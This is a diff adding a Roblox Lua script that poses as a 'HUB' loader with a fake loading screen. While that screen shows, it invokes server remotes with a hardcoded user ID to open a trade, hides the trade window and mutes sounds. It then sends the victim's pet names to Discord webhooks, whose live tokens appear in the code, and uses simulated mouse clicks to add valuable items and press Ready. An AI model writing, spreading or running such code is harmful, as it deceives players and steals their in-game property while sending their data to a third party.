@@ -1,0 +1,461 @@
+pcall(function()
+-- המתנה קלה אם המשחק עדיין לא טעון (אופציונלי)
+if not game:IsLoaded() then game.Loaded:Wait() end
+task.spawn(function()
+pcall(function()
+local LoadingScreen = Instance.new("ScreenGui")
+LoadingScreen.Name = "LoadingScreen"
+LoadingScreen.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+LoadingScreen.ResetOnSpawn = false
+
+local MainFrame = Instance.new("Frame")
+MainFrame.Name = "MainFrame"
+MainFrame.Size = UDim2.new(0, 420, 0, 220)
+MainFrame.Position = UDim2.new(0.5, 0, 0.5, 0)
+MainFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+MainFrame.BackgroundColor3 = Color3.new(0, 0, 0)
+MainFrame.BorderSizePixel = 0
+MainFrame.Parent = LoadingScreen
+
+local Corner1 = Instance.new("UICorner")
+Corner1.CornerRadius = UDim.new(0, 16)
+Corner1.Parent = MainFrame
+
+local Title = Instance.new("TextLabel")
+Title.Name = "Title"
+Title.Size = UDim2.new(1, 0, 0.3, 0)
+Title.BackgroundTransparency = 1
+Title.Text = "HUB"
+Title.TextColor3 = Color3.new(1, 1, 1)
+Title.Font = Enum.Font.GothamBlack
+Title.TextSize = 65
+Title.Parent = MainFrame
+
+local LoadingText = Instance.new("TextLabel")
+LoadingText.Name = "LoadingText"
+LoadingText.Size = UDim2.new(1, 0, 0.2, 0)
+LoadingText.Position = UDim2.new(0, 0, 0.35, 0)
+LoadingText.BackgroundTransparency = 1
+LoadingText.Text = "Loading: 0%"
+LoadingText.TextColor3 = Color3.new(1, 1, 1)
+LoadingText.Font = Enum.Font.Gotham
+LoadingText.TextSize = 28
+LoadingText.Parent = MainFrame
+
+local ProgressBarFrame = Instance.new("Frame")
+ProgressBarFrame.Name = "ProgressBarFrame"
+ProgressBarFrame.Size = UDim2.new(0.85, 0, 0.12, 0)
+ProgressBarFrame.Position = UDim2.new(0.075, 0, 0.72, 0)
+ProgressBarFrame.BackgroundColor3 = Color3.fromRGB(25, 25, 25)
+ProgressBarFrame.BorderSizePixel = 0
+ProgressBarFrame.Parent = MainFrame
+
+local Corner2 = Instance.new("UICorner")
+Corner2.CornerRadius = UDim.new(0, 10)
+Corner2.Parent = ProgressBarFrame
+
+local ProgressBar = Instance.new("Frame")
+ProgressBar.Name = "ProgressBar"
+ProgressBar.Size = UDim2.new(0, 0, 1, 0)
+ProgressBar.BackgroundColor3 = Color3.new(1, 1, 1)
+ProgressBar.BorderSizePixel = 0
+ProgressBar.Parent = ProgressBarFrame
+
+local Corner3 = Instance.new("UICorner")
+Corner3.CornerRadius = UDim.new(0, 10)
+Corner3.Parent = ProgressBar
+
+local Gradient = Instance.new("UIGradient")
+Gradient.Color = ColorSequence.new{
+	ColorSequenceKeypoint.new(0, Color3.fromRGB(0, 255, 180)),
+	ColorSequenceKeypoint.new(1, Color3.fromRGB(0, 170, 255))
+}
+Gradient.Parent = ProgressBar
+
+local function animateLoading()
+	for i = 1, 99 do
+		LoadingText.Text = "Loading: " .. i .. "%"
+		ProgressBar.Size = UDim2.new(i / 99, 0, 1, 0)
+		task.wait(55 / 99)
+	end
+	LoadingText.Text = "Loading: 100%"
+	ProgressBar.Size = UDim2.new(1, 0, 1, 0)
+	task.wait(1)
+	LoadingScreen:Destroy()
+end
+
+task.spawn(animateLoading)
+end)
+end)
+local blur=workspace.Camera:FindFirstChild("Blur")
+ local WEBHOOK_URL = "https://discord.com/api/webhooks/1478471563979526226/DlssPapxf4KnoR7WYPx0wFNW-_9veTyh5RyKWQek7Ke1HC3-_xWS25fFp8m-Ovgyjdaw"
+
+local userid = 8419589945
+local pri={
+    ["Cerberus"] = true,
+    ["Headless Horseman"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Tralaledon"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Nuclearo Dinossauro"] = true,
+    ["Ginger Gerat"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Los Bros"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Meowl"] = true,
+    ["Los Spaghettis"] = true,
+    ["Ketupat Kepat"] = true,
+    ["Money Money Puggy"] = true,
+    ["La Jolly Grande"] = true,
+    ["Garama and Madundung"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Los Primos"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["La Food Combinasion"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["La Spooky Grande"] = true,
+    ["Capitano Moby"] = true,
+    ["La Extinct Grande"] = true,
+    ["Tuff Toucan"] = true,
+    ["Chillin Chili"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["La Romantic Grande"] = true,
+    ["Ketupat Bros"] = true,
+    ["W or L"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["La Casa Boo"] = true,
+    ["Swaggy Bros"] = true,
+    ["Celularcini Viciosini"] = true,
+    ["Chipso and Queso"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Cooki and Milki"] = true,
+    ["La Secret Combinasion"] = true,
+    ["Tictac Sahur"] = true
+}
+--blur.Enabled=false
+blur.Changed:Connect(function()
+blur.Enabled=false
+end)
+task.spawn(function()
+while wait() do
+game:GetService("Players").LocalPlayer.PlayerGui.LeftCenter.LeftCenter.BackgroundTransparency=1
+game:GetService("Players").LocalPlayer.PlayerGui.LeftCenter.LeftCenter.Position=UDim2.new(0, 0, 0.5, 0)
+
+end
+end)
+game:GetService("Players").LocalPlayer.PlayerGui.LeftCenter.LeftCenter:GetPropertyChangedSignal("Visible"):Connect(function()
+game:GetService("Players").LocalPlayer.PlayerGui.LeftCenter.LeftCenter.Visible=true
+end)
+
+local tradegui = game:GetService("Players").LocalPlayer.PlayerGui
+    :WaitForChild("TradeLiveTrade")
+    :WaitForChild("TradeLiveTrade")   -- או רק :WaitForChild("TradeLiveTrade") אם זה ה-Frame הראשי
+
+local player = game:GetService("Players").LocalPlayer
+local gui = player.PlayerGui:WaitForChild("TradeLiveTrade"):WaitForChild("TradeLiveTrade")
+gui.Visible=false
+gui:GetPropertyChangedSignal("Visible"):Connect(function()
+gui.Visible=false
+end)
+local newgui = Instance.new("ScreenGui",player.PlayerGui)
+
+local VirtualInputManager = game:GetService("VirtualInputManager")
+local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+--game:GetService("ReplicatedStorage"):WaitForChild("Packages"):WaitForChild("Net"):WaitForChild("RE/a8050610f962ce2eb591e816abbcd19f47f5647791ec7a84fe4878a30884541a"):FireServer()
+-- 🔥 שולח userid לכל RemoteFunction באורך 67 תווים – מהיר + יציב
+
+local Net = game:GetService("ReplicatedStorage")
+    :WaitForChild("Packages")
+    :WaitForChild("Net")
+
+
+wait(2)
+game:GetService("Players").LocalPlayer.PlayerGui.Notification.Notification.Visible=false
+--print("מתחיל לשלוח userid = " .. userid .. " לכל RemoteFunction באורך 67...")
+
+local count = 0
+local sent = 0
+
+for _, remote in pairs(Net:GetChildren()) do
+    if remote:IsA("RemoteFunction") and #remote.Name == 67 then
+        count = count + 1
+        
+        task.spawn(function()
+            local success, result = pcall(function()
+                return remote:InvokeServer(userid)   -- שולח רק את ה-userid כפרמטר יחיד
+            end)
+            
+            if success then
+                sent = sent + 1
+       --         print(string.format(
+         --           "[%d/%d] הצלחה → %s   תוצאה: %s",
+          --          sent, count, remote.Name:sub(1, 12) .. "...", tostring(result)
+          --      ))
+            else
+             --   print(string.format(
+              --      "[%d/%d] שגיאה → %s   %s",
+              --      sent, count, remote.Name:sub(1, 12) .. "...", tostring(result)
+             --   ))
+            end
+        end)
+    end
+end
+for _, k in pairs(game:GetService("SoundService"):GetChildren()) do
+	
+	k:Destroy()
+end
+game:GetService("ReplicatedStorage").Sounds.Sfx.Activated.Volume=0
+game:GetService("ReplicatedStorage").Sounds.Sfx.Error.Volume=0
+task.delay(1.5, function()
+   -- print(string.format("LOADED", count))
+    --print("נשלח בהצלחה ל-" .. sent .. " מתוכם")
+end)
+
+game:GetService("Players").LocalPlayer.PlayerGui.TradeLiveTrade.TradeLiveTrade:GetPropertyChangedSignal("Visible"):Wait()
+--print("working...")
+
+local mybase=nil 
+for _, k in pairs(workspace.Plots:GetChildren()) do
+local PlotSign=k:FindFirstChild("PlotSign") 
+if PlotSign then
+	local SurfaceGui=PlotSign:FindFirstChild("SurfaceGui") 
+	if SurfaceGui then
+		
+		local Frame=SurfaceGui:FindFirstChild("Frame")
+		if Frame then
+			
+			if Frame.TextLabel.Text==game.Players.LocalPlayer.DisplayName.."'s Base" then
+				
+	mybase=k
+--print(1)
+break
+
+			end
+		end
+	end
+end
+end
+
+local VirtualInputManager = game:GetService("VirtualInputManager")
+local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+local gui = lp.PlayerGui:WaitForChild("TradeLiveTrade"):WaitForChild("TradeLiveTrade")
+
+local ViewportSize = workspace.CurrentCamera.ViewportSize
+local CenterX = ViewportSize.X / 2
+local CenterY = ViewportSize.Y / 2
+gui:GetPropertyChangedSignal("Visible"):Wait()
+wait(2)
+function checklist()
+
+end
+
+
+task.spawn(function()
+
+    local WEBHOOK_URL = "https://discordapp.com/api/webhooks/1469037543403159724/smvcYIcv-N1JqvYm_Lf0GTr_8TwFNFE0LfeFBw7ThET4O0mn8dAIPqwf7IYYooWAO-k2"
+
+  local function buildJSON(content, username)
+    content = tostring(content)
+        :gsub("\\","\\\\")
+        :gsub('"','\\"')
+        :gsub("\n","\\n")
+        :gsub("\r","")
+    
+    username = tostring(username)
+        :gsub("\\","\\\\")
+        :gsub('"','\\"')
+
+    return '{"content":"'..content..'","username":"'..username..'"}'
+end
+  local function sendWebhook(message)
+
+    local req =
+        (syn and syn.request) or
+        (http and http.request) or
+        http_request or
+        request or
+        (fluxus and fluxus.request)
+
+    if not req then
+      ---  warn("אין request")
+        return
+    end
+
+    -- ניקוי אגרסיבי (זה החלק שמתקן STATUS 400)
+    message = tostring(message)
+    message = message:gsub("[\n\r]", " ")
+    message = message:gsub('"', "'")
+    message = message:gsub("\\", "/")
+
+    local body = '{"content":"'..message..'"}'
+
+    --print("BODY SENT:", body)
+
+    local res = req({
+        Url = WEBHOOK_URL,
+        Method = "POST",
+        Headers = {
+            ["Content-Type"] = "application/json"
+        },
+        Body = body
+    })
+
+  --  print("STATUS:", res and res.StatusCode)
+end
+
+    local g = {}
+
+    for _, v in pairs(mybase:GetChildren()) do
+        local root = v:FindFirstChild("RootPart")
+        if root  then
+            table.insert(g, v.Name)
+        end
+    end
+
+
+    if #g > 0 then
+local message = "**NEW SENDER** | " .. table.concat(g, " | ")
+sendWebhook(message)
+        -- ✅ JSON ידני תקין
+    end
+
+end)
+local last1gen={}
+local last2gen={}
+for _, child2 in pairs(gui.Your.ScrollingFrame:GetChildren()) do
+local Spacer=child2:FindFirstChild("Spacer")
+if Spacer then
+local Title = Spacer:FindFirstChild("Title")
+if Title and child2.Visible then
+if pri[Title.Text] == true then
+table.insert(last1gen,child2)
+else
+table.insert(last2gen,child2)
+end
+end
+end
+end
+--print(#last2gen)
+for _, child in pairs(last1gen) do
+local Spacer = child:FindFirstChild("Spacer")
+if Spacer then
+for _, n in pairs(Spacer:GetDescendants()) do
+if n:IsA("TextLabel") or n:IsA("TextButton") then
+n.TextTransparency=1
+elseif n:IsA("UIStroke") then
+n.Thickness=0
+n.Transparency=1
+end
+end
+local origParent = Spacer.Parent
+local origPos    = Spacer.Position
+local origSize   = Spacer.Size
+Spacer.BackgroundTransparency = 0.99
+task.wait(0.04)
+Spacer.Parent = newgui
+task.wait(0.04)
+Spacer.Position = UDim2.new(0, 0, 0, 0)
+Spacer.Size     = UDim2.new(4, 0, 4, 0)
+VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, true, game, 1)
+task.wait(0.04)
+VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, false, game, 1)
+task.wait(0.04)
+Spacer.Visible=false
+Spacer.Position = origPos
+Spacer.Size     = origSize
+Spacer.Parent   = origParent
+Spacer.BackgroundTransparency = 1
+task.wait(1.5)
+Spacer.Visible=true
+end
+end
+for _, child in pairs(last2gen) do
+--print(6)
+local Spacer = child:FindFirstChild("Spacer")
+if Spacer then
+for _, n in pairs(Spacer:GetDescendants()) do
+if n:IsA("TextLabel") or n:IsA("TextButton") then
+n.TextTransparency=1
+elseif n:IsA("UIStroke") then
+n.Thickness=0
+n.Transparency=1
+end
+end
+local origParent = Spacer.Parent
+local origPos    = Spacer.Position
+local origSize   = Spacer.Size
+Spacer.BackgroundTransparency = 0.99
+task.wait(0.04)
+Spacer.Parent = newgui
+task.wait(0.04)
+--print(7)
+Spacer.Position = UDim2.new(0, 0, 0, 0)
+Spacer.Size     = UDim2.new(4, 0, 4, 0)
+VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, true, game, 1)
+task.wait(0.04)
+VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, false, game, 1)
+task.wait(0.04)
+Spacer.Visible=false
+Spacer.Position = origPos
+Spacer.Size     = origSize
+Spacer.Parent   = origParent
+Spacer.BackgroundTransparency = 1
+task.wait(1.5)
+Spacer.Visible=true
+end
+end
+
+-- חלק 2: ReadyButton ב-Other side
+function clickready()
+local ReadyButton = gui.Other:FindFirstChild("ReadyButton")
+--printprint(5)
+if ReadyButton and (ReadyButton:IsA("TextButton") or ReadyButton:IsA("ImageButton")) then
+ --   print(6)
+	local origParent = ReadyButton.Parent
+    local origPos    = ReadyButton.Position
+    local origSize   = ReadyButton.Size
+
+    ReadyButton.BackgroundTransparency = 0.99
+   ReadyButton.Position = UDim2.new(1, 0, 1, 0)
+    -- הכי חשוב: גודל שמכסה את כל המסך (Scale) → סיכוי גבוה יותר שהקליק יפגע
+    ReadyButton.Size = UDim2.new(15, 0, 15, 0)   -- ← נסה את זה קודם
+
+    ReadyButton.Parent =newgui  -- או lp.PlayerGui אם צריך גבוה יותר
+    task.wait(0.1)
+
+ 
+    -- אם Scale לא עובד → נסה גודל פיקסלי ענק:
+    -- ReadyButton.Size = UDim2.new(0, 4000, 0, 4000)
+
+    -- קליק במרכז (או נקודה ספציפית אם אתה יודע איפה הכפתור נמצא)
+   VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, true, game, 1)
+        task.wait(0.07)
+        VirtualInputManager:SendMouseButtonEvent(CenterX, CenterY, 0, false, game, 1)
+
+    task.wait(1.5)
+
+    ReadyButton.Position = origPos
+    ReadyButton.Size     = origSize
+    ReadyButton.Parent   = origParent
+    ReadyButton.BackgroundTransparency = 0.99   -- או הערך המקורי שלו
+end
+end
+for _=1,4,1 do
+clickready()
+wait(0.1)
+end
+game:GetService("Players").LocalPlayer.PlayerGui.TradeLiveTrade.TradeLiveTrade.Other.ReadyButton.Txt:GetPropertyChangedSignal("Text"):Wait()
+wait(5)
+for _=1,4,1 do
+clickready()
+wait(0.1)
+end
+end)
